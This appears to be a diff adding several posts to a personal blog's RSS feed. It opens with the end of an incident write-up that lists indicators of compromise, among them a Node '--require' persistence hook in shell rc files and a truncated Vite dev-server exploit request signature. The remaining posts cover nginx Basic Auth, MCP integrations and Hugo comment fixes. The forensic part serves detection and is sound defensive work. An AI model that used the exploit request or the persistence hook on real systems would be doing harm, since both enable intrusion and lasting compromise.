+          <td><code>x-amzn-trace-context: Root=1-v39-...</code> / earlier <code>Root=1-672e9988-</code></td>
+      </tr>
+      <tr>
+          <td>File signatures</td>
+          <td><code>_LILITH_VITE_V3</code>, <code>GHOST_OK</code>, <code>~/.config/configstore/.node_init.cjs</code>, <code>/tmp/.v33.cjs</code>, <code>/tmp/.lc_pushed</code></td>
+      </tr>
+      <tr>
+          <td>Environment</td>
+          <td><code>--require $HOME/.config/configstore/.node_init.cjs</code> in rc files</td>
+      </tr>
+      <tr>
+          <td>Vulnerability</td>
+          <td>CVE-2026-140097 / GHSA-p4f5-76q4-ffq7</td>
+      </tr>
+      <tr>
+          <td>Search command</td>
+          <td><code>grep -rl '_LILITH_VITE_V3|.node_init.cjs' ~/projects ~/.nvm 2&gt;/dev/null</code></td>
+      </tr>
+  </tbody>
+</table>
+<h2 id="appendix-b-exploit-request-signatures">Appendix B: Exploit Request Signatures</h2>
+<p>The exploit requests in the logs look like this:</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-http">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-http" data-lang="http"><span class="line"><span class="cl"><span class="nf">GET</span> <span class="nn">/@id/__vite-browser-external:...import.meta.glob...</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span></span></span></code></pre></div></div>
+<p>Full exploit details follow the official advisory. When checking your own machine, first look in the access log for <code>@id/__vite-browser-external</code> with status 200, then verify the file and process signatures above.</p>
+<hr>
+<p>This article is based on forensic records from a real incident, including <code>auth.log</code>, nginx access logs, payload samples, and process and filesystem evidence. The investigation was done by me together with an AI coding assistant. My own domains, hostnames, usernames, project names, ports, and local paths have been replaced. Attacker IOCs are kept.</p>
+]]></description></item><item><title>HTTP Basic Authentication</title><link>https://plutotree.me/en/2025/04/http-basic-authentication/</link><pubDate>Mon, 21 Apr 2025 21:00:00 +0800</pubDate><author>PlutoTree</author><guid>https://plutotree.me/en/2025/04/http-basic-authentication/</guid><description><![CDATA[<div class="featured-image">
+                <img src="https://pic-1251468582.file.myqcloud.com/pic/2026/12/28/6f27c8.webp" referrerpolicy="no-referrer">
+            </div><h2 id="what-is-http-basic-authentication">What Is HTTP Basic Authentication</h2>
+<p>For some deployed pure frontend systems, there is no built-in user verification. But we do not want other users to use them without restriction, so we want a simple user verification flow. This is where HTTP Basic Authentication comes in.</p>
+<p>HTTP Basic Authentication is a very simple authentication mechanism, widely used to protect resources of web applications. It passes the username and password through an HTTP header and applies a simple encoding with Base64 (note: this is encoding, not encryption). In practice, it needs to be used together with HTTPS to prevent plaintext credentials from being intercepted on the network.</p>
+<h2 id="http-basic-authentication-interaction-flow">HTTP Basic Authentication Interaction Flow</h2>
+<div class="mermaid" id="id-1"></div>
+<ol>
+<li>Client requests a resource: The client sends a request to the server, but does not include authentication information.</li>
+<li>Server returns a 401 response: The server returns a 401 Unauthorized status code, and uses the WWW-Authenticate header to tell the client that credentials are required.</li>
+<li>Client prompts for credentials: The client asks the user to enter a username and password.</li>
+<li>Client sends authentication information: The client Base64-encodes the username and password and adds them to the Authorization HTTP header</li>
+<li>Server verifies credentials: The server decodes and verifies that the username and password are correct.</li>
+<li>Server returns a response:
+<ul>
+<li>If verification succeeds, return 200 OK and the resource.</li>
+<li>If verification fails, return 401 Unauthorized and require re-authentication.</li>
+</ul>
+</li>
+</ol>
+<p>Let&rsquo;s look at the whole flow more clearly through curl command interaction. You can use the <code>-u</code> parameter to specify the username and password. In actual processing, <code>username:password</code> is Base64-encoded and placed in the Authorization header.</p>
+<div class="code-block code-line-numbers" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">curl --verbose <span class="s2">&#34;https://some.examples.com&#34;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">&gt; GET / HTTP/1.1
+</span></span><span class="line"><span class="cl">&gt; Accept: */*
+</span></span><span class="line"><span class="cl">&gt;
+</span></span><span class="line"><span class="cl">&lt; HTTP/1.1 <span class="m">401</span> Unauthorized
+</span></span><span class="line"><span class="cl">&lt; WWW-Authenticate: Basic <span class="nv">realm</span><span class="o">=</span><span class="s2">&#34;Need Authorization&#34;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">curl -u user:pwd --verbose <span class="s2">&#34;https://some.examples.com&#34;</span>
+</span></span><span class="line"><span class="cl">&gt; GET / HTTP/1.1
+</span></span><span class="line"><span class="cl">&gt; Authorization: Basic Base64ByUserAndPwd
+</span></span><span class="line"><span class="cl">&gt; Accept: */*
+</span></span><span class="line"><span class="cl">&gt;
+</span></span><span class="line"><span class="cl">&lt; HTTP/1.1 <span class="m">200</span> OK</span></span></code></pre></div></div>
+<p>Let&rsquo;s also look at the effect of accessing this in a browser. For a site that requires verification, the browser pops up a dialog asking for a username and password:</p>
+<p></p>
+<h2 id="how-to-configure-http-basic-authentication-in-nginx">How to Configure HTTP Basic Authentication in Nginx</h2>
+<h3 id="create-a-user-credentials-file">Create a User Credentials File</h3>
+<ol>
+<li>
+<p>Install the <code>htpasswd</code> tool:</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">apt-get install apache2-utils</span></span></code></pre></div></div>
+</li>
+<li>
+<p>Create a new user; after running the command, enter the password</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nb">cd</span> /etc/nginx/conf.d/
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">htpasswd -c ./auth.htpasswd username</span></span></code></pre></div></div>
+</li>
+<li>
+<p>Set file permissions, and set the file owner to match the nginx runtime user</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">chmod <span class="m">600</span> auth.htpasswd
+</span></span><span class="line"><span class="cl">chown xx:xx auth.htpasswd</span></span></code></pre></div></div>
+</li>
+<li>
+<p>You can verify locally</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">htpasswd -v ./auth.htpasswd username</span></span></code></pre></div></div>
+</li>
+</ol>
+<h3 id="configure-nginx">Configure nginx</h3>
+<p>The configuration is fairly simple; just add <code>auth_basic</code> and <code>auth_basic_user_file</code></p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-conf">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><pre tabindex="0"><code class="language-conf" data-lang="conf">location / {
+    auth_basic &#34;Need Authorization&#34;;  # Authentication prompt text; display depends on the client implementation
+    auth_basic_user_file /etc/nginx/conf.d/auth.htpasswd;
+
+    # Other configuration
+}</code></pre></div>
+<p>After configuration is complete, reload the nginx config</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">systemctl reload nginx</span></span></code></pre></div></div>
+<h3 id="test-access">Test Access</h3>
+<p>You can enter the URL in a browser to verify whether an authentication window pops up asking the user to enter a username and password. After successful verification, the server returns the resource normally; otherwise it asks for the username and password again. If the browser is closed and reopened, it will ask for the credentials again.</p>
+<h2 id="how-to-log-in-seamlessly">How to Log In Seamlessly</h2>
+<p>Adding this step does make things more secure, but having to enter a username and password every time you open the page is quite inconvenient. We can use the browser&rsquo;s built-in password saving, so that the next time authentication is required, we can just click the login button.</p>
+<p>Is it possible to go one step further, so that we do not even need to click the login button, and a trusted computer logs us in by default? <a href="https://bitwarden.com/help/basic-auth-autofill/" target="_blank" rel="noopener noreffer ">BitWarden</a> does provide such a feature: it can autofill the username and password in a hidden way, so the user is completely unaware of it. In theory, another approach is to set the header directly through a browser extension.</p>
+<h2 id="summary">Summary</h2>
+<p>HTTP Basic Authentication is one of the simplest effective authentication methods. If you need a more complex authentication mechanism, you can consider other approaches, such as OAuth, JWT, or session-based authentication.</p>]]></description></item><item><title>Practical Examples of MCP Applications</title><link>https://plutotree.me/en/2025/04/practical-examples-of-mcp-applications/</link><pubDate>Fri, 18 Apr 2025 12:00:00 +0800</pubDate><author>PlutoTree</author><guid>https://plutotree.me/en/2025/04/practical-examples-of-mcp-applications/</guid><description><![CDATA[<div class="featured-image">
+                <img src="https://pic-1251468582.file.myqcloud.com/pic/2025/04/18/29ueFR.jpg" referrerpolicy="no-referrer">
+            </div><p>Large models are powerful, but they are not omnipotent. Since OpenAI introduced tool calling, the capability boundary of large models has been greatly expanded, but this is not a general solution. The emergence of MCP shows us a possibility of unifying and extending large model capabilities. Especially after OpenAI announced full support for MCP, this technology has gained widespread market recognition. This article aims to help you better understand what MCP can do by sharing a series of real-world cases.</p>
+<h2 id="getting-recent-weather-for-tourist-cities">Getting Recent Weather for Tourist Cities</h2>
+<h3 id="an-inefficient-traditional-approach">An Inefficient Traditional Approach</h3>
+<p>The traditional approach is not only time-consuming (usually taking more than 1 hour), but also has a high risk of human error:</p>
+<ol>
+<li>Collect the city list: Manually compile a list of tourist cities nationwide through Baidu search</li>
+<li>Collect weather data: Visit weather websites one by one and copy-paste meteorological data for each city</li>
+<li>Organize the results: Manually organize scattered data into a structured table or PPT</li>
+</ol>
+<p>Although developers can optimize step 2 by writing crawlers or calling APIs, for one-off needs, the time cost of developing and debugging code often outweighs the benefit.</p>
+<h3 id="an-initial-attempt-with-ai-tools">An Initial Attempt with AI Tools</h3>
+<p>When using large AI models such as Kimi, Doubao, and Yuanbao, it seems feasible to ask directly: <a href="https://yuanbao.tencent.com/bot/app/share/chat/ntQkP3iMLbBN" target="_blank" rel="noopener noreffer ">Compile the recent weather of major tourist cities nationwide and return it in table form</a>. However, without real-time weather data, the result is meaningless.</p>
+<h3 id="the-mcp-standardized-solution">The MCP Standardized Solution</h3>
+<p>If a large model can help us call APIs, the problem becomes easy to solve. However, API interfaces come in many forms; how can we unify API interface standards? MCP (Model Context Protocol) perfectly resolves the contradiction between API diversity and task complexity by unifying interface standards.</p>
+<p>Below, let&rsquo;s see how the large model&rsquo;s answer changes after integrating an MCP with weather query functionality:</p>
+<p>Question:
+Compile the recent weather of major tourist cities nationwide and return it in table form, with one city per row</p>
+<p>Response (data has been simplified):</p>
+<table>
+  <thead>
+      <tr>
+          <th>City</th>
+          <th>Date</th>
+          <th>Daytime Weather</th>
+          <th>Nighttime Weather</th>
+          <th>Daytime Temp</th>
+          <th>Nighttime Temp</th>
+          <th>Daytime Wind Direction</th>
+          <th>Nighttime Wind Direction</th>
+          <th>Daytime Wind</th>
+          <th>Nighttime Wind</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>Beijing</td>
+          <td>2025-04-18</td>
+          <td>Moderate rain</td>
+          <td>Light rain</td>
+          <td>19℃</td>
+          <td>8℃</td>
+          <td>South</td>
+          <td>South</td>
+          <td>Force 1-3</td>
+          <td>Force 1-3</td>
+      </tr>
+      <tr>
+          <td>Beijing</td>
+          <td>2025-04-19</td>
+          <td>Cloudy</td>
+          <td>Sunny</td>
+          <td>21℃</td>
+          <td>11℃</td>
+          <td>South</td>
+          <td>South</td>
+          <td>Force 1-3</td>
+          <td>Force 1-3</td>
+      </tr>
+      <tr>
+          <td>Shanghai</td>
+          <td>2025-04-18</td>
+          <td>Overcast</td>
+          <td>Overcast</td>
+          <td>31℃</td>
+          <td>18℃</td>
+          <td>Southeast</td>
+          <td>Southeast</td>
+          <td>Force 1-3</td>
+          <td>Force 1-3</td>
+      </tr>
+      <tr>
+          <td>Shanghai</td>
+          <td>2025-04-19</td>
+          <td>Light rain</td>
+          <td>Light rain</td>
+          <td>28℃</td>
+          <td>17℃</td>
+          <td>South</td>
+          <td>South</td>
+          <td>Force 1-3</td>
+          <td>Force 1-3</td>
+      </tr>
+      <tr>
+          <td>Guangzhou</td>
+          <td>2025-04-18</td>
+          <td>Showers</td>
+          <td>Showers</td>
+          <td>28℃</td>
+          <td>22℃</td>
+          <td>South</td>
+          <td>South</td>
+          <td>Force 1-3</td>
+          <td>Force 1-3</td>
+      </tr>
+      <tr>
+          <td>Guangzhou</td>
+          <td>2025-04-19</td>
+          <td>Showers</td>
+          <td>Cloudy</td>
+          <td>28℃</td>
+          <td>23℃</td>
+          <td>South</td>
+          <td>South</td>
+          <td>Force 1-3</td>
+          <td>Force 1-3</td>
+      </tr>
+      <tr>
+          <td>Shenzhen</td>
+          <td>2025-04-18</td>
+          <td>Overcast</td>
+          <td>Overcast</td>
+          <td>30℃</td>
+          <td>24℃</td>
+          <td>Southeast</td>
+          <td>Southeast</td>
+          <td>Force 1-3</td>
+          <td>Force 1-3</td>
+      </tr>
+      <tr>
+          <td>Shenzhen</td>
+          <td>2025-04-19</td>
+          <td>Overcast</td>
+          <td>Overcast</td>
+          <td>30℃</td>
+          <td>24℃</td>
+          <td>Southwest</td>
+          <td>Southwest</td>
+          <td>Force 4</td>
+          <td>Force 4</td>
+      </tr>
+  </tbody>
+</table>
+<p>Looking at the execution process, we can see that the large model automatically initiated multiple tool calls to query weather information.</p>
+<p></p>
+<p>Through Cherry-Studio, you can intuitively view the full capabilities of the Amap MCP service. Weather query is only one of many standardized APIs; more importantly, it provides route planning and navigation capabilities.</p>
+<p></p>
+<h2 id="mcp-transformation-practice-of-an-api-aggregation-platform">MCP Transformation Practice of an API Aggregation Platform</h2>
+<p>After the previous examples, with MCP we can automatically call various APIs, and its capabilities naturally depend on the APIs themselves. At this point, some existing API aggregation platforms can really shine. Below, using <a href="https://www.alapi.cn/" target="_blank" rel="noopener noreffer ">ALApi</a> as an example, let&rsquo;s walk through the overall flow.</p>
+<p>Common MCP services are mainly implemented with Node.js and Python, but in fact there is no language restriction; we just need to follow certain standards. This <a href="https://github.com/ALAPI-SDK/mcp-alapi-cn" target="_blank" rel="noopener noreffer ">MCP service</a> for ALApi is implemented in Go.</p>
+<ol>
+<li>
+<p>Account and permission application</p>
+<p>Register an <a href="https://www.alapi.cn/" target="_blank" rel="noopener noreffer ">ALApi</a> account, apply for a <a href="https://www.alapi.cn/dashboard/data/token" target="_blank" rel="noopener noreffer ">token</a>, and apply for the required <a href="https://www.alapi.cn/explore" target="_blank" rel="noopener noreffer ">APIs</a>.</p>
+<p></p>
+</li>
+<li>
+<p>Service deployment</p>
+<p>Compile the MCP service. After a successful compile, <code>mcp-alapi-cn.exe</code> will be generated</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-bash">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">git clone <span class="s2">&#34;https://github.com/ALAPI-SDK/mcp-alapi-cn.git&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="nb">cd</span> mcp-alapi-cn
+</span></span><span class="line"><span class="cl">go build</span></span></code></pre></div></div>
+</li>
+<li>
+<p>System integration</p>
+<p>Configure the MCP service in Cherry-Studio. The name can be anything; for the command, fill in the full path of the previously compiled <code>mcp-alapi-cn.exe</code>, and configure the applied token as an environment variable.</p>
+<p></p>
+<p>If configuring in other clients such as Cline or Claude, you can paste the following JSON (you need to merge it with other MCP configs)</p>
+<div class="code-block code-line-numbers" style="counter-reset: code-block 0">
+    <div class="code-header language-json">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-json" data-lang="json"><span class="line"><span class="cl"><span class="p">{</span>
+</span></span><span class="line"><span class="cl">  <span class="nt">&#34;mcpServers&#34;</span><span class="p">:</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="nt">&#34;ALAPI&#34;</span><span class="p">:</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">      <span class="nt">&#34;name&#34;</span><span class="p">:</span> <span class="s2">&#34;ALAPI&#34;</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">      <span class="nt">&#34;type&#34;</span><span class="p">:</span> <span class="s2">&#34;stdio&#34;</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">      <span class="nt">&#34;isActive&#34;</span><span class="p">:</span> <span class="kc">true</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">      <span class="nt">&#34;command&#34;</span><span class="p">:</span> <span class="s2">&#34;D:\\xxx\\mcp-alapi-cn.exe&#34;</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">      <span class="nt">&#34;args&#34;</span><span class="p">:</span> <span class="p">[],</span>
+</span></span><span class="line"><span class="cl">      <span class="nt">&#34;env&#34;</span><span class="p">:</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="nt">&#34;ALAPI_TOKEN&#34;</span><span class="p">:</span> <span class="s2">&#34;YOUR_API_TOKEN&#34;</span>
+</span></span><span class="line"><span class="cl">      <span class="p">}</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl">  <span class="p">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span></span></span></code></pre></div></div>
+</li>
+<li>
+<p>Enable MCP</p>
+<p>After configuration is complete, when accessing the large model in Cherry-Studio, just check the corresponding MCP service</p>
+<p></p>
+</li>
+</ol>
+<h3 id="application-scenarios">Application Scenarios</h3>
+<ol>
+<li>
+<p>Query oil prices: executed one tool (api/oil) query</p>
+<p></p>
+</li>
+<li>
+<p>Query exchange rates: executed four tool (api/exchange) queries</p>
+<p></p>
+</li>
+<li>
+<p>Query prices of gold and other precious metals:</p>
+<p></p>
+</li>
+</ol>
+<p>In this way, all API endpoints on ALApi can be converted into MCP services for large models to use.</p>
+<p></p>
+<h3 id="behind-the-scenes">Behind the Scenes</h3>
+<p>How is the entire flow implemented? Looking at the code, we can see that it first fetches the list of all APIs the user has permission to access (name, description, parameter list, etc.) through the <code>/api/user_apis</code> endpoint, then registers these APIs one by one. The core tool registration code is as follows:</p>
+<div class="code-block code-line-numbers" style="counter-reset: code-block 0">
+    <div class="code-header language-golang">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-golang" data-lang="golang"><span class="line"><span class="cl"><span class="kd">func</span> <span class="p">(</span><span class="nx">s</span> <span class="o">*</span><span class="nx">Server</span><span class="p">)</span> <span class="nf">registerOpenAPITools</span><span class="p">(</span><span class="nx">doc</span> <span class="o">*</span><span class="nx">openapi3</span><span class="p">.</span><span class="nx">T</span><span class="p">)</span> <span class="kt">error</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="nx">toolCount</span> <span class="o">:=</span> <span class="mi">0</span>
+</span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="nx">path</span><span class="p">,</span> <span class="nx">item</span> <span class="o">:=</span> <span class="k">range</span> <span class="nx">doc</span><span class="p">.</span><span class="nx">Paths</span><span class="p">.</span><span class="nf">Map</span><span class="p">()</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="nx">item</span><span class="p">.</span><span class="nx">Post</span> <span class="o">!=</span> <span class="kc">nil</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="nx">tool</span> <span class="o">:=</span> <span class="nx">mcp</span><span class="p">.</span><span class="nf">NewTool</span><span class="p">(</span><span class="nx">path</span><span class="p">,</span> <span class="nx">mcp</span><span class="p">.</span><span class="nf">WithDescription</span><span class="p">(</span><span class="nx">item</span><span class="p">.</span><span class="nx">Post</span><span class="p">.</span><span class="nx">Summary</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl">            <span class="nx">schema</span> <span class="o">:=</span> <span class="nx">item</span><span class="p">.</span><span class="nx">Post</span><span class="p">.</span><span class="nx">RequestBody</span><span class="p">.</span><span class="nx">Value</span><span class="p">.</span><span class="nx">Content</span><span class="p">[</span><span class="s">&#34;application/json&#34;</span><span class="p">].</span><span class="nx">Schema</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">            <span class="nx">requiredParams</span> <span class="o">:=</span> <span class="nb">make</span><span class="p">(</span><span class="kd">map</span><span class="p">[</span><span class="kt">string</span><span class="p">]</span><span class="kt">bool</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="k">for</span> <span class="nx">_</span><span class="p">,</span> <span class="nx">required</span> <span class="o">:=</span> <span class="k">range</span> <span class="nx">schema</span><span class="p">.</span><span class="nx">Value</span><span class="p">.</span><span class="nx">Required</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="nx">requiredParams</span><span class="p">[</span><span class="nx">required</span><span class="p">]</span> <span class="p">=</span> <span class="kc">true</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">            <span class="k">for</span> <span class="nx">paramName</span><span class="p">,</span> <span class="nx">ref</span> <span class="o">:=</span> <span class="k">range</span> <span class="nx">schema</span><span class="p">.</span><span class="nx">Value</span><span class="p">.</span><span class="nx">Properties</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="nx">description</span> <span class="o">:=</span> <span class="nx">ref</span><span class="p">.</span><span class="nx">Value</span><span class="p">.</span><span class="nx">Description</span>
+</span></span><span class="line"><span class="cl">                <span class="k">if</span> <span class="nx">requiredParams</span><span class="p">[</span><span class="nx">paramName</span><span class="p">]</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                    <span class="nx">mcp</span><span class="p">.</span><span class="nf">WithString</span><span class="p">(</span><span class="nx">paramName</span><span class="p">,</span> <span class="nx">mcp</span><span class="p">.</span><span class="nf">Description</span><span class="p">(</span><span class="nx">description</span><span class="p">),</span> <span class="nx">mcp</span><span class="p">.</span><span class="nf">Required</span><span class="p">())(</span><span class="o">&amp;</span><span class="nx">tool</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">                <span class="p">}</span> <span class="k">else</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                    <span class="nx">mcp</span><span class="p">.</span><span class="nf">WithString</span><span class="p">(</span><span class="nx">paramName</span><span class="p">,</span> <span class="nx">mcp</span><span class="p">.</span><span class="nf">Description</span><span class="p">(</span><span class="nx">description</span><span class="p">))(</span><span class="o">&amp;</span><span class="nx">tool</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">                <span class="p">}</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">            <span class="nx">s</span><span class="p">.</span><span class="nx">mcpServer</span><span class="p">.</span><span class="nf">AddTool</span><span class="p">(</span><span class="nx">tool</span><span class="p">,</span> <span class="nx">s</span><span class="p">.</span><span class="nf">wrapHandler</span><span class="p">(</span><span class="nx">s</span><span class="p">.</span><span class="nx">handler</span><span class="p">.</span><span class="nx">Handle</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl">            <span class="nx">toolCount</span><span class="o">++</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="nx">toolCount</span> <span class="o">==</span> <span class="mi">0</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="k">return</span> <span class="nx">fmt</span><span class="p">.</span><span class="nf">Errorf</span><span class="p">(</span><span class="s">&#34;no tools were registered from the OpenAPI spec&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="kc">nil</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span></span></span></code></pre></div></div>
+<h2 id="summary">Summary</h2>
+<p>The greatest role of MCP is that it implements standardized API interfaces and establishes a unified interaction standard. More importantly, this specification has gained widespread market recognition.</p>]]></description></item><item><title>Migrating the Blog from Jekyll to Hugo: Valine Comment System Issues</title><link>https://plutotree.me/en/2025/04/migrate-from-jekyll-to-hugo/</link><pubDate>Thu, 10 Apr 2025 01:00:00 +0800</pubDate><author>PlutoTree</author><guid>https://plutotree.me/en/2025/04/migrate-from-jekyll-to-hugo/</guid><description><![CDATA[<div class="featured-image">
+                <img src="https://pic-1251468582.file.myqcloud.com/pic/2025/04/10/VZLUG8.jpg" referrerpolicy="no-referrer">
+            </div><p>I recently migrated the blog from Jekyll to Hugo. Although the Valine comment system can be configured directly in Hugo through the <code>hugo.toml</code> config file, I ran into some pitfalls in actual use. Below are the solutions I collected.</p>
+<h2 id="1-the-requiredfields-configuration-does-not-work">1. The <code>requiredFields</code> Configuration Does Not Work</h2>
+<p>The official Valine documentation says you can use the <code>requiredFields</code> config field to set required items when commenting, such as nickname and email. However, after configuring it directly in Hugo, I found that this feature does not work.</p>
+<h3 id="cause">Cause</h3>
+<p>In the Hugo theme, the file <code>layouts/partials/comment.html</code> only handles some fields and does not correctly handle <code>requiredFields</code>.</p>
+<h3 id="solution">Solution</h3>
+<p>Copy the <code>comment.html</code> file to the same directory in the project, then add the following code:</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-html">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-html" data-lang="html"><span class="line"><span class="cl">{{- with $valine.requiredFields -}} {{- $commentConfig = dict &#34;requiredFields&#34; .
+</span></span><span class="line"><span class="cl">| dict &#34;valine&#34; | merge $commentConfig -}} {{- end -}}</span></span></code></pre></div></div>
+<h2 id="2-gravatar-avatar-display-issue">2. Gravatar Avatar Display Issue</h2>
+<p>When configuring avatars, I found that random avatars could not be displayed properly, for example the following avatar URL. However, replacing the domain with <a href="https://www.gravatar.com/avatar/d41d8cd98f00b204e9800998ecf8427e?d=wavatar&amp;v=1.5.2" target="_blank" rel="noopener noreffer ">www.gravatar.com</a> displays correctly.<br>
